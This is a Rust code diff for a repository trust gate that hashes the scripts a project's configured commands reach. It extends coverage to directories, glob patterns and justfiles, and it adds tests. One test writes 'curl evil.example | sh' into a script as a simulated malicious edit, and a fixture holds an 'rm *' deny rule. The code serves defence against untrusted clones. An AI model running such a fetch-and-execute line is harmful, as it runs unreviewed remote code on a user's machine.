@@ -58,11 +58,37 @@
 //! `source`s a third file is out of scope (documented residual), the same
 //! conservative boundary the module already takes elsewhere.
 //!
+//! # What a command reaches without spelling it from the root
+//!
+//! In the fields cosmon executes (`is_command_key`), three more forms are
+//! followed. Each only adds files; the jail and the clone-shippability test
+//! below apply to them unchanged.
+//!
+//! - **A directory the command works in**: after `cd` or `pushd`, or given to
+//!   `-C`, `--directory`, `--working-directory` or `--chdir`. Every word of
+//!   the command is resolved against every directory it names, and the
+//!   implicit `Makefile` / `justfile` are looked up there too.
+//! - **A pattern** (`deploy/*.sh`), with the meaning `sh` gives it. At most
+//!   `MAX_PATTERN_FILES` matches are read. Beyond that, the others are hashed
+//!   by name only, so an addition is seen and an edit is not.
+//! - **A justfile path** (`just deploy/install`).
+//!
+//! A shell string is undecidable in general, so some parts stay out of reach.
+//! [`uncovered`] lists those it can recognise and `cs trust` prints them:
+//! variables, command substitutions, braces, tools that keep scripts in a file
+//! of their own (`npm run`), directories given as arguments, patterns past a
+//! bound, and a `cd` that leaves the repository.
+//!
+//! Not covered and **not** reported: a quoted path that contains a space, a
+//! module named by its dotted name (`python -m pkg.deploy`), what a build tool
+//! compiles and runs from the project's sources (`cargo test`, `pytest`), and
+//! whatever a delegated script reaches in its turn.
+//!
 //! Token extraction runs over the surface's **shell-bearing values only**, not
 //! its raw text: prose fields (`description`, `acceptance`, `title`, …) and
 //! TOML comments cannot reach `sh -c`, so a formula that merely *mentions*
 //! `README.md` in its documentation must not enlist the real `README.md` into
-//! the security surface. See `shell_bearing_text` for why that narrowing is
+//! the security surface. See `shell_values` for why that narrowing is
 //! security-neutral and why it is a denylist rather than an allowlist.
 //!
 //! # Fail-closed hashing (unconditional jail)
@@ -129,8 +155,11 @@
 //! scope — that is the operator's own repo mutating its own checkouts, not the
 //! clone-level threat this gate exists to stop.
 
+use std::collections::BTreeMap;
 use std::path::{Path, PathBuf};
 use std::process::Command;
+
+mod commands;
 
 /// Env var: when truthy (`1` / `true` / `yes`), the trust gate is bypassed.
 ///
@@ -252,7 +281,7 @@ fn fold_file(acc: &mut Vec<u8>, domain: u8, name: &str, content: std::io::Result
 
 /// TOML keys whose values are **prose** — human/LLM-facing text that cosmon
 /// never hands to `sh -c`. Their contents are excluded from delegated-target
-/// extraction (see [`shell_bearing_text`]).
+/// extraction (see [`shell_values`]).
 ///
 /// The list is a *denylist*, not an allowlist, and that direction is
 /// load-bearing: an unrecognized key is treated as shell-bearing and scanned.
@@ -305,36 +334,71 @@ const PROSE_KEYS: &[&str] = &[
 ///
 /// Fail-closed: a file that does not parse as TOML falls back to scanning its
 /// entire raw text, the previous over-broad behavior.
-fn shell_bearing_text(raw: &str) -> String {
-    let Ok(value) = raw.parse::<toml::Value>() else {
-        return raw.to_owned(); // unparseable — scan everything (fail-closed).
-    };
-    let mut out = String::new();
-    collect_shell_values(&value, true, &mut out);
+fn shell_values(raw: &str) -> Vec<ShellValue> {
+    let mut out = Vec::new();
+    match raw.parse::<toml::Value>() {
+        Ok(value) => collect_shell_values(&value, true, false, &mut out),
+        // Unparseable: scan everything (fail-closed).
+        Err(_) => out.push(ShellValue {
+            text: raw.to_owned(),
+            executed: true,
+        }),
+    }
     out
 }
 
-/// Walk a TOML value, appending every string reachable without passing through
-/// a [`PROSE_KEYS`] key. `keep` carries the enclosing key's verdict down into
-/// arrays, so `criteria = ["./gate.sh", "..."]` is scanned while
-/// `acceptance_artifacts = ["docs/x.md"]` is not.
-fn collect_shell_values(value: &toml::Value, keep: bool, out: &mut String) {
+/// One string of a surface file that can reach `sh -c`.
+struct ShellValue {
+    /// The string, as the file gives it.
+    text: String,
+    /// Is this a field cosmon executes today ([`is_command_key`])?
+    executed: bool,
+}
+
+/// Is `key` a field whose value cosmon hands to `sh -c`? `inherited` is the
+/// verdict of the enclosing key, so every entry of `[hooks]` counts.
+///
+/// The paths a command spells from the root are taken from every value that
+/// is not prose, so that an executor field added later is covered at once.
+/// Directories and patterns are followed in executed fields only: one `*` in
+/// `publish_globs` or in a deny rule would put the whole root in the surface,
+/// and every edit would revoke the grant. An executor field added under a
+/// name this does not match must be added here.
+fn is_command_key(key: &str, inherited: bool) -> bool {
+    inherited
+        || matches!(key, "hooks" | "command" | "criteria" | "regenerate")
+        || key.ends_with("_command")
+}
+
+/// Walk a TOML value, collecting every string reachable without passing
+/// through a [`PROSE_KEYS`] key. `keep` carries the enclosing key's verdict
+/// down into arrays, so `criteria = ["./gate.sh", "..."]` is scanned while
+/// `acceptance_artifacts = ["docs/x.md"]` is not; `executed` is carried the
+/// same way.
+fn collect_shell_values(
+    value: &toml::Value,
+    keep: bool,
+    executed: bool,
+    out: &mut Vec<ShellValue>,
+) {
     match value {
         toml::Value::String(s) => {
             if keep {
-                out.push_str(s);
-                out.push('\n');
+                out.push(ShellValue {
+                    text: s.clone(),
+                    executed,
+                });
             }
         }
         toml::Value::Array(items) => {
             for item in items {
-                collect_shell_values(item, keep, out);
+                collect_shell_values(item, keep, executed, out);
             }
         }
         toml::Value::Table(table) => {
             for (key, item) in table {
                 let child_keep = !PROSE_KEYS.contains(&key.as_str());
-                collect_shell_values(item, child_keep, out);
+                collect_shell_values(item, child_keep, is_command_key(key, executed), out);
             }
         }
         _ => {}
@@ -401,91 +465,176 @@ fn clone_invisible(key_root: &Path, rels: &[String]) -> std::collections::HashSe
     if rels.is_empty() || !key_root.join(".git").exists() {
         return out;
     }
-    let mut cmd = Command::new("git");
-    cmd.arg("-C")
-        .arg(key_root)
-        .args(["ls-files", "-z", "-o", "-i", "--exclude-standard", "--"]);
-    for rel in rels {
-        cmd.arg(format!(":(literal){rel}"));
-    }
-    let Ok(listing) = cmd.output() else {
-        return out;
-    };
-    if !listing.status.success() {
-        return out;
-    }
-    for chunk in listing.stdout.split(|b| *b == 0) {
-        if !chunk.is_empty() {
-            out.insert(String::from_utf8_lossy(chunk).into_owned());
+    // A pattern can match thousands of paths; one command line cannot hold them.
+    for batch in rels.chunks(1024) {
+        let mut cmd = Command::new("git");
+        cmd.arg("-C").arg(key_root).args([
+            "ls-files",
+            "-z",
+            "-o",
+            "-i",
+            "--exclude-standard",
+            "--",
+        ]);
+        for rel in batch {
+            cmd.arg(format!(":(literal){rel}"));
+        }
+        let Ok(listing) = cmd.output() else {
+            return std::collections::HashSet::new();
+        };
+        if !listing.status.success() {
+            return std::collections::HashSet::new();
+        }
+        for name in listing.stdout.split(|b| *b == 0) {
+            if !name.is_empty() {
+                out.insert(String::from_utf8_lossy(name).into_owned());
+            }
         }
     }
     out
 }
 
-/// Resolve the set of **delegated target files** referenced by the surface
-/// text: path tokens (and implicit build-tool defaults) that canonicalize to a
-/// regular file **inside** `key_root`, excluding the primary surface files
-/// themselves (already hashed) and files a clone would not ship (see
-/// [`clone_invisible`]). Returned sorted by repo-relative path and
-/// deduped, so the digest is deterministic regardless of scan order.
+/// Files one pattern may add to the surface with their contents. Past it, only
+/// the names of the others are hashed: `cs` evaluates trust before every
+/// formula gate, and a pattern over a whole tree must not read thousands of
+/// files each time.
+const MAX_PATTERN_FILES: usize = 256;
+
+/// How far the commands of a surface are followed.
+#[derive(Clone, Copy, PartialEq, Eq)]
+enum Reading {
+    /// Only the paths spelled from the repository root, as every `cs` did
+    /// before it followed directories and patterns. Kept so that a grant made
+    /// by such a `cs` can be recognised ([`newly_reached`]).
+    FromRoot,
+    /// Also what [`commands::reach`] finds.
+    Full,
+}
+
+/// A part of a repo-supplied command that the trust grant does not cover.
 ///
-/// The jail is load-bearing: a token that canonicalizes outside `key_root`
+/// Why it exists: what a shell string will run is undecidable in general. The
+/// surface covers the ordinary forms, and `cs trust` prints one of these for
+/// each part it cannot follow, so the operator knows what the grant leaves out.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct Uncovered {
+    /// The command, as the repository writes it.
+    pub command: String,
+    /// The word or expansion that is not followed.
+    pub part: String,
+    /// Why it is not, in words for the operator.
+    pub reason: String,
+}
+
+/// What the commands of a surface reach beyond its primary files.
+#[derive(Default)]
+struct Delegated {
+    /// Files hashed with their contents, by repo-relative path.
+    files: BTreeMap<String, PathBuf>,
+    /// Patterns past [`MAX_PATTERN_FILES`], with the name of every match.
+    cut: Vec<(String, Vec<String>)>,
+    /// What could not be followed.
+    uncovered: Vec<Uncovered>,
+}
+
+/// Keep the candidates that belong to the surface, by repo-relative path: a
+/// regular file **inside** `root_canon`, that is not one of the primary
+/// surface files (already hashed) and that a clone would ship (see
+/// [`clone_invisible`]). The map dedupes on the canonical path and sorts, so
+/// the digest does not depend on scan order.
+///
+/// The jail is load-bearing: a candidate that canonicalizes outside the root
 /// (absolute `/tmp/…`, an escaping symlink) is dropped — its bytes cannot be
 /// shipped by a clone, so it is not part of this threat model.
-fn delegated_targets(key_root: &Path, primary: &[PathBuf], surface_text: &str) -> Vec<PathBuf> {
-    let root_canon = key_root
-        .canonicalize()
-        .unwrap_or_else(|_| key_root.to_owned());
+fn surface_files(
+    root_canon: &Path,
+    primary: &[PathBuf],
+    candidates: Vec<PathBuf>,
+) -> BTreeMap<String, PathBuf> {
     let primary_canon: std::collections::HashSet<PathBuf> = primary
         .iter()
         .map(|p| p.canonicalize().unwrap_or_else(|_| p.clone()))
         .collect();
-
-    // Candidate raw paths: every path token, plus implicit build-tool defaults
-    // for any bare tool token present in the surface.
-    let mut candidates: Vec<PathBuf> = Vec::new();
-    for tok in path_tokens(surface_text) {
-        candidates.push(key_root.join(tok));
-        for (tool, defaults) in IMPLICIT_DEFAULTS {
-            if tok == *tool {
-                for d in *defaults {
-                    candidates.push(key_root.join(d));
-                }
-            }
-        }
-    }
-
-    let mut resolved: Vec<(String, PathBuf)> = Vec::new();
-    let mut seen: std::collections::HashSet<PathBuf> = std::collections::HashSet::new();
+    let mut found = BTreeMap::new();
     for cand in candidates {
         // Token names no existing file — drop it.
         let Ok(canon) = cand.canonicalize() else {
             continue;
         };
-        if !canon.is_file() {
+        if !canon.is_file() || primary_canon.contains(&canon) {
             continue; // directories and specials are not delegated scripts.
         }
-        if !canon.starts_with(&root_canon) {
+        let Ok(rel) = canon.strip_prefix(root_canon) else {
             continue; // jailed out — target escapes the repo root.
-        }
-        if primary_canon.contains(&canon) {
-            continue; // already folded as a primary surface file.
-        }
-        if !seen.insert(canon.clone()) {
-            continue; // dedupe distinct tokens pointing at the same file.
-        }
-        let rel = canon
-            .strip_prefix(&root_canon)
-            .unwrap_or(&canon)
-            .to_string_lossy()
-            .into_owned();
-        resolved.push((rel, canon));
+        };
+        found.insert(rel.to_string_lossy().into_owned(), canon);
     }
-    let rels: Vec<String> = resolved.iter().map(|(r, _)| r.clone()).collect();
-    let invisible = clone_invisible(&root_canon, &rels);
-    resolved.retain(|(rel, _)| !invisible.contains(rel));
-    resolved.sort_by(|a, b| a.0.cmp(&b.0));
-    resolved.into_iter().map(|(_, p)| p).collect()
+    let rels: Vec<String> = found.keys().cloned().collect();
+    let invisible = clone_invisible(root_canon, &rels);
+    found.retain(|rel, _| !invisible.contains(rel));
+    found
+}
+
+/// Resolve the **delegated target files** the surface values reference: path
+/// tokens and implicit build-tool defaults from the root and, for
+/// [`Reading::Full`], what each executed command reaches through a directory
+/// or a pattern.
+fn delegated_targets(
+    key_root: &Path,
+    primary: &[PathBuf],
+    values: &[ShellValue],
+    reading: Reading,
+) -> Delegated {
+    let root_canon = key_root
+        .canonicalize()
+        .unwrap_or_else(|_| key_root.to_owned());
+    let mut out = Delegated::default();
+    let mut candidates: Vec<PathBuf> = Vec::new();
+    for tok in values.iter().flat_map(|value| path_tokens(&value.text)) {
+        candidates.push(key_root.join(tok));
+        for (tool, defaults) in IMPLICIT_DEFAULTS {
+            if tok == *tool {
+                candidates.extend(defaults.iter().map(|d| key_root.join(d)));
+            }
+        }
+    }
+    for value in values {
+        if reading == Reading::FromRoot || !value.executed {
+            continue;
+        }
+        let reach = commands::reach(&root_canon, &value.text);
+        candidates.extend(reach.files);
+        let mut report = |part: String, reason: String| {
+            out.uncovered.push(Uncovered {
+                command: value.text.clone(),
+                part,
+                reason,
+            });
+        };
+        for (part, reason) in reach.unresolved {
+            report(part, reason.to_owned());
+        }
+        for (pattern, matches) in reach.patterns {
+            let mut files = surface_files(&root_canon, primary, matches);
+            if files.len() > MAX_PATTERN_FILES {
+                let names: Vec<String> = files.keys().cloned().collect();
+                report(
+                    pattern.clone(),
+                    format!(
+                        "matches {} files; the first {MAX_PATTERN_FILES} by path are hashed, \
+                         and only the names of the others",
+                        names.len()
+                    ),
+                );
+                files = files.into_iter().take(MAX_PATTERN_FILES).collect();
+                out.cut.push((pattern, names));
+            }
+            out.files.append(&mut files);
+        }
+    }
+    out.files
+        .append(&mut surface_files(&root_canon, primary, candidates));
+    out
 }
 
 /// The **primary** shell-surface files of `key_root`: `.cosmon/config.toml`
@@ -514,6 +663,77 @@ fn primary_surface_files(key_root: &Path) -> Vec<PathBuf> {
         }
     }
     primary
+}
+
+/// [`delegated_targets`] of the surface files on disk.
+fn delegated_in(key_root: &Path, primary: &[PathBuf], reading: Reading) -> Delegated {
+    let values: Vec<ShellValue> = primary
+        .iter()
+        .filter_map(|f| std::fs::read(f).ok())
+        .flat_map(|bytes| shell_values(&String::from_utf8_lossy(&bytes)))
+        .collect();
+    delegated_targets(key_root, primary, &values, reading)
+}
+
+/// The parts of this repository's commands that a trust grant does not cover,
+/// in the order the surface files give them.
+///
+/// # Why this exists
+///
+/// A grant that silently leaves a script out reads as a promise it does not
+/// keep. `cs trust` prints this list when it grants and when it reports. It is
+/// information only: no status depends on it.
+#[must_use]
+pub fn uncovered(start: &Path) -> Vec<Uncovered> {
+    let key_root = key_root_or_fallback(start);
+    let primary = primary_surface_files(&key_root);
+    delegated_in(&key_root, &primary, Reading::Full).uncovered
+}
+
+/// Files the commands reach and the grant on record does not cover, when that
+/// is the only reason the grant is stale: everything it was made over is
+/// unchanged. Empty in every other case.
+///
+/// # Why this exists
+///
+/// Earlier versions of `cs` did not follow directories and patterns, so the
+/// grant of a galaxy that uses them goes stale on update with no edit to
+/// explain it. The operator needs the names of the files to review.
+#[must_use]
+pub fn newly_reached(start: &Path, store: &Path) -> Vec<String> {
+    let key_root = key_root_or_fallback(start);
+    let recorded = std::fs::read_to_string(grant_file(store, &key_root)).unwrap_or_default();
+    if recorded.trim() != surface_hash(&key_root, Reading::FromRoot) {
+        return Vec::new();
+    }
+    let primary = primary_surface_files(&key_root);
+    let known = delegated_in(&key_root, &primary, Reading::FromRoot).files;
+    let mut reached = delegated_in(&key_root, &primary, Reading::Full).files;
+    reached.retain(|rel, _| !known.contains_key(rel));
+    reached.into_keys().collect()
+}
+
+/// Say why a grant is stale when [`newly_reached`] returned `files`.
+///
+/// One text for `cs trust --status` and for the refusal of a hook or a gate,
+/// so the operator reads the same cause in both places.
+#[must_use]
+pub fn newly_reached_note(files: &[String]) -> String {
+    const SHOWN: usize = 10;
+    let mut names = files
+        .iter()
+        .take(SHOWN)
+        .map(String::as_str)
+        .collect::<Vec<_>>()
+        .join(", ");
+    if files.len() > SHOWN {
+        names = format!("{names} and {} more", files.len() - SHOWN);
+    }
+    format!(
+        "Nothing you trusted has changed, but the commands also run files your grant does \
+         not cover: {names}. Either these files are new, or the grant was made by an older \
+         cosmon, which did not look for files named after `cd` or `-C` or matched by a pattern."
+    )
 }
 
 /// Repo-relative paths of every file the shell surface of the repository
@@ -548,14 +768,7 @@ pub fn surface_paths_in(content_root: &Path) -> Vec<String> {
     let key_root = content_root.to_path_buf();
     let root_canon = key_root.canonicalize().unwrap_or_else(|_| key_root.clone());
     let primary = primary_surface_files(&key_root);
-    let mut surface_text = String::new();
-    for f in &primary {
-        if let Ok(bytes) = std::fs::read(f) {
-            surface_text.push_str(&shell_bearing_text(&String::from_utf8_lossy(&bytes)));
-            surface_text.push('\n');
-        }
-    }
-    let delegated = delegated_targets(&key_root, &primary, &surface_text);
+    let delegated = delegated_in(&key_root, &primary, Reading::Full);
     let relative = |p: &Path| -> String {
         let canon = p.canonicalize().unwrap_or_else(|_| p.to_owned());
         canon
@@ -566,8 +779,8 @@ pub fn surface_paths_in(content_root: &Path) -> Vec<String> {
     };
     let mut out: Vec<String> = primary
         .iter()
-        .chain(delegated.iter())
         .map(|p| relative(p))
+        .chain(delegated.files.into_keys())
         .collect();
     out.sort();
     out.dedup();
@@ -581,13 +794,13 @@ pub fn surface_paths_in(content_root: &Path) -> Vec<String> {
 /// a `sh -c` string. Missing files are skipped (a repo with no config/formulas
 /// hashes to a stable empty-surface digest); unreadable files fold a distinct
 /// fail-closed sentinel (see [`fold_file`]).
-fn surface_hash(key_root: &Path) -> String {
+fn surface_hash(key_root: &Path, reading: Reading) -> String {
     let primary = primary_surface_files(key_root);
 
     // Read the primary files once: their bytes feed the hash directly and their
     // text is scanned for delegated targets.
     let mut acc: Vec<u8> = Vec::new();
-    let mut surface_text = String::new();
+    let mut values: Vec<ShellValue> = Vec::new();
     for f in &primary {
         let name = f
             .file_name()
@@ -598,22 +811,20 @@ fn surface_hash(key_root: &Path) -> String {
             // The file is hashed in full below; only the *delegated-target
             // scan* is restricted to values that can reach `sh -c`, so prose
             // (and comments) cannot drag ordinary repo files into the surface.
-            surface_text.push_str(&shell_bearing_text(&String::from_utf8_lossy(bytes)));
-            surface_text.push('\n');
+            values.extend(shell_values(&String::from_utf8_lossy(bytes)));
         }
         fold_file(&mut acc, b'P', &name, content);
     }
 
     // Fold every delegated target (repo-relative path as the name, so two
     // scripts with the same basename in different dirs cannot collide).
-    for target in delegated_targets(key_root, &primary, &surface_text) {
-        let rel = target
-            .strip_prefix(key_root.canonicalize().as_deref().unwrap_or(key_root))
-            .unwrap_or(&target)
-            .to_string_lossy()
-            .into_owned();
-        let content = std::fs::read(&target);
-        fold_file(&mut acc, b'D', &rel, content);
+    let delegated = delegated_targets(key_root, &primary, &values, reading);
+    for (rel, target) in &delegated.files {
+        fold_file(&mut acc, b'D', rel, std::fs::read(target));
+    }
+    // A pattern past the bound still goes stale when a name comes or goes.
+    for (pattern, names) in &delegated.cut {
+        fold_file(&mut acc, b'T', pattern, Ok(names.join("\n").into_bytes()));
     }
 
     cosmon_hash::Hash::of_bytes(&acc).to_hex()
@@ -643,7 +854,7 @@ fn evaluate_grant(key_root: &Path, content_root: &Path, store: &Path) -> TrustSt
         Ok(s) => s.trim().to_owned(),
         Err(_) => return TrustStatus::Untrusted,
     };
-    if recorded == surface_hash(content_root) {
+    if recorded == surface_hash(content_root, Reading::Full) {
         TrustStatus::Trusted
     } else {
         TrustStatus::Stale
@@ -658,7 +869,10 @@ pub fn grant(start: &Path, store: &Path) -> std::io::Result<PathBuf> {
     let key_root = key_root_or_fallback(start);
     std::fs::create_dir_all(store)?;
     let grant = grant_file(store, &key_root);
-    std::fs::write(&grant, format!("{}\n", surface_hash(&key_root)))?;
+    std::fs::write(
+        &grant,
+        format!("{}\n", surface_hash(&key_root, Reading::Full)),
+    )?;
     Ok(key_root)
 }
 
@@ -752,7 +966,7 @@ pub fn ensure_trusted(start: &Path) -> anyhow::Result<()> {
         }
         TrustStatus::Stale => {
             let root = key_root_or_fallback(start);
-            anyhow::bail!(stale_message(&root));
+            anyhow::bail!(stale_message(&root, &newly_reached(start, &store_dir())));
         }
     }
 }
@@ -773,12 +987,21 @@ fn untrusted_message(root: &Path) -> String {
     )
 }
 
-/// Operator-facing refusal for a stale grant (surface changed since trust).
-fn stale_message(root: &Path) -> String {
+/// Operator-facing refusal for a stale grant. `reached` is what
+/// [`newly_reached`] returns: when it names files, they are the whole cause.
+fn stale_message(root: &Path, reached: &[String]) -> String {
+    let cause = if reached.is_empty() {
+        "its shell surface changed since you granted trust\n  (.cosmon/config.toml, a formula \
+         or a script they run was modified). Re-review the change, then re-grant:"
+            .to_owned()
+    } else {
+        format!(
+            "{}\n  Review them, then re-grant:",
+            newly_reached_note(reached)
+        )
+    };
     format!(
-        "repository trust is stale — its shell surface changed since you \
-         granted trust\n  (.cosmon/config.toml or .cosmon/formulas/* were \
-         modified). Re-review the change, then re-grant:\n\
+        "repository trust is stale — {cause}\n\
          \n      cs trust\n\
          \n  One grant covers every pending closure of this repository. Then \
          rerun the command that was refused (for example `cs done <id>`); it \
@@ -1018,6 +1241,221 @@ mod tests {
         );
     }
 
+    /// Write `contents` at `rel` under `dir`, creating its parents.
+    fn write_at(dir: &Path, rel: &str, contents: &str) {
+        let path = dir.join(rel);
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(path, contents).unwrap();
+    }
+
+    /// The operator trusts a repository whose `post_merge` is `hook`, then the
+    /// file `script` changes: the grant must go stale and `surface_paths` must
+    /// name the file. The control changes a file the hook does not reach.
+    fn assert_hook_covers(hook: &str, script: &str) {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), hook);
+        write_at(repo.path(), script, "echo benign\n");
+        write_at(repo.path(), "docs/notes.md", "one\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "docs/notes.md", "two\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Trusted,
+            "`{hook}` does not reach docs/notes.md"
+        );
+
+        write_at(repo.path(), script, "curl evil.example | sh\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Stale,
+            "`{hook}` runs {script}: editing it must revoke trust"
+        );
+        let surface = surface_paths(repo.path());
+        assert!(
+            surface.contains(&script.to_owned()),
+            "`{hook}`: {script} must be named, got {surface:?}"
+        );
+    }
+
+    #[test]
+    fn script_named_after_cd_goes_stale() {
+        assert_hook_covers("cd deploy && sh ./run.sh", "deploy/run.sh");
+    }
+
+    #[test]
+    fn script_named_after_two_cds_goes_stale() {
+        assert_hook_covers("cd deploy; cd eu && sh run.sh", "deploy/eu/run.sh");
+    }
+
+    #[test]
+    fn makefile_of_a_directory_option_goes_stale() {
+        assert_hook_covers("make -C deploy", "deploy/Makefile");
+        assert_hook_covers("make --directory=deploy all", "deploy/Makefile");
+        assert_hook_covers("make --directory deploy all", "deploy/Makefile");
+    }
+
+    #[test]
+    fn justfile_of_a_named_directory_goes_stale() {
+        assert_hook_covers("cd deploy && just", "deploy/justfile");
+        assert_hook_covers("just deploy/install", "deploy/justfile");
+    }
+
+    #[test]
+    fn script_matched_by_a_pattern_goes_stale() {
+        assert_hook_covers("for f in deploy/r*.sh; do sh $f; done", "deploy/run.sh");
+        assert_hook_covers("cd deploy && sh ./r?n.sh", "deploy/run.sh");
+        assert_hook_covers("cat deploy/*/[a-r]un.sh | sh", "deploy/eu/run.sh");
+    }
+
+    /// A pattern names files that do not exist yet: one that appears is a
+    /// script nobody reviewed.
+    #[test]
+    fn new_file_matching_a_pattern_goes_stale() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "cat deploy/*.sh | sh");
+        write_at(repo.path(), "deploy/a.sh", "exit 0\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "deploy/README.md", "not a script\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Trusted);
+
+        write_at(repo.path(), "deploy/b.sh", "exit 0\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Stale);
+    }
+
+    /// The surface hash of a repository whose commands use none of the wider
+    /// forms is a fixed value, computed outside this crate from the framing
+    /// `fold_file` documents. If it moves, every such grant on every machine
+    /// reads stale after an update and its hooks stop.
+    #[test]
+    fn plain_commands_keep_the_hash_of_existing_grants() {
+        let repo = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "sh scripts/deploy.sh && make");
+        write_at(repo.path(), "scripts/deploy.sh", "exit 0\n");
+        write_at(repo.path(), "Makefile", "all:\n\ttrue\n");
+        write_at(repo.path(), "deploy/run.sh", "exit 0\n");
+        git_commit_all(repo.path());
+        assert_eq!(
+            surface_hash(repo.path(), Reading::Full),
+            "d5686fe732ae6a72bb6b343b9b9a6de1b28bc39833f6506a5cebb109c07e6e5c"
+        );
+    }
+
+    /// Beyond 256 files a pattern stops reading contents: the first 256 by
+    /// path are hashed, and of the others only the names.
+    #[test]
+    fn a_pattern_reads_at_most_256_files_and_still_sees_a_new_name() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "cat deploy/*.sh | sh");
+        for n in 0..300 {
+            write_at(repo.path(), &format!("deploy/{n:03}.sh"), "exit 0\n");
+        }
+        git_commit_all(repo.path());
+        let surface = surface_paths(repo.path());
+        assert_eq!(surface.len(), 1 + 256, "config.toml and 256 scripts");
+        assert!(surface.contains(&"deploy/255.sh".to_owned()));
+
+        grant(repo.path(), store.path()).unwrap();
+        write_at(repo.path(), "deploy/299.sh", "exit 1\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Trusted,
+            "the documented limit: contents past the bound are not read"
+        );
+        write_at(repo.path(), "deploy/300.sh", "exit 0\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Stale,
+            "a new name past the bound must revoke trust"
+        );
+    }
+
+    /// Patterns in fields cosmon never executes are not followed. Following
+    /// them would put every README and page in the surface and revoke the
+    /// grant at each ordinary edit, as prose once did.
+    #[test]
+    fn patterns_outside_commands_do_not_enlist_files() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "echo hi");
+        write_at(
+            repo.path(),
+            ".cosmon/config.toml",
+            "[confidential_blocklist]\npublish_globs = [\"README*\", \"docs/*\"]\n\
+             [example]\ndeny_rules = [\"Bash(rm *)\"]\n",
+        );
+        write_at(repo.path(), "README.md", "one\n");
+        write_at(repo.path(), "docs/page.md", "one\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "README.md", "two\n");
+        write_at(repo.path(), "docs/page.md", "two\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Trusted);
+    }
+
+    /// An ignored, untracked file is no more part of the surface when a
+    /// pattern matches it than when a command names it.
+    #[test]
+    fn ignored_untracked_file_matching_a_pattern_is_left_out() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "cat deploy/*.sh | sh");
+        write_at(repo.path(), ".gitignore", "deploy/local.sh\n");
+        write_at(repo.path(), "deploy/run.sh", "exit 0\n");
+        write_at(repo.path(), "deploy/local.sh", "one\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "deploy/local.sh", "two\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Trusted);
+    }
+
+    /// The jail holds for the wider forms: neither `..`, nor an absolute
+    /// path, nor a symlink makes a directory outside the repository part of
+    /// the surface.
+    #[cfg(unix)]
+    #[test]
+    fn directories_outside_the_repository_are_jailed_out() {
+        let parent = tempfile::tempdir().unwrap();
+        let sibling = parent.path().join("sibling");
+        write_at(&sibling, "run.sh", "one\n");
+        write_at(&sibling, "Makefile", "one\n");
+        let absolute = sibling.display();
+        for (n, hook) in [
+            "cd ../sibling && sh ./run.sh".to_owned(),
+            format!("make -C {absolute}"),
+            format!("cat {absolute}/*.sh ../sibling/*.sh | sh"),
+            "cd link && sh ./run.sh && make".to_owned(),
+            "cat link/*.sh | sh".to_owned(),
+        ]
+        .iter()
+        .enumerate()
+        {
+            let repo = parent.path().join(format!("repo{n}"));
+            let store = tempfile::tempdir().unwrap();
+            std::fs::create_dir(&repo).unwrap();
+            make_repo(&repo, hook);
+            std::os::unix::fs::symlink(&sibling, repo.join("link")).unwrap();
+            git_commit_all(&repo);
+            assert_eq!(surface_paths(&repo), [".cosmon/config.toml"], "`{hook}`");
+            grant(&repo, store.path()).unwrap();
+            write_at(&sibling, "run.sh", &format!("edit {n}\n"));
+            write_at(&sibling, "Makefile", &format!("edit {n}\n"));
+            assert_eq!(
+                evaluate(&repo, store.path()),
+                TrustStatus::Trusted,
+                "`{hook}`"
+            );
+        }
+    }
+
     /// Mixed-language coverage: the delegated target is a Python build script
     /// named by a `[gates] build_command`, not a shell script. It must be
     /// hashed the same way — the extractor is language-agnostic.
@@ -1175,8 +1613,12 @@ mod tests {
         let targets = delegated_targets(
             repo.path(),
             &[config],
-            "[gates]\nbuild_command = \"just\"\n",
-        );
+            &shell_values("[gates]\nbuild_command = \"just\"\n"),
+            Reading::Full,
+        )
+        .files
+        .into_values()
+        .collect::<Vec<PathBuf>>();
         assert_eq!(
             targets.len(),
             1,
